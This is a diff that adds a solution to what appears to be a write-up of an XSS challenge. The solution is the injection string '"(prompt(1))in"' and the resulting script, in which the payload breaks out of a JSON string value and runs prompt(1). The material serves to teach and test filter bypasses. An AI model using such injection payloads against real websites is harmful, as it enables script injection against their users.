@@ -476,6 +476,18 @@ function escape(input) {
 ```
  
 ### Solutions
+
+```
+"(prompt(1))in"
+```
+
+```html
+<script>                                    
+    var data = {"action":"login","message":"Welcome back, "(prompt(1))in"."};          
+    if (data.action === "login")            
+        document.write(data.message)        
+</script>
+```
  
 ### Background Info
  
